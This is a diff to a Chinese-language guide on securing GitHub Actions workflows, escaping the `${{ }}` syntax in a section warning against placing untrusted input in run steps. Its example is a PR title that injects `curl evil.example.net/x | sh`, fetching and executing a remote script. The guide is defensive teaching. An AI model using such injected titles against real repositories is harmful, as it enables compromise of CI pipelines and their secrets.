@@ -194,7 +194,7 @@ permissions:
 
 ### 外部輸入不要直接放進 run
 
-PR 標題、分支名稱、issue 內容都是**別人可以決定的文字**。`${{ }}` 是在執行前直接把文字貼進腳本：
+PR 標題、分支名稱、issue 內容都是**別人可以決定的文字**。<code v-pre>${{ }}</code> 是在執行前直接把文字貼進腳本：
 
 ```yaml
 # ❌ PR 標題取名叫 "; curl evil.example.net/x | sh; " 就會被執行
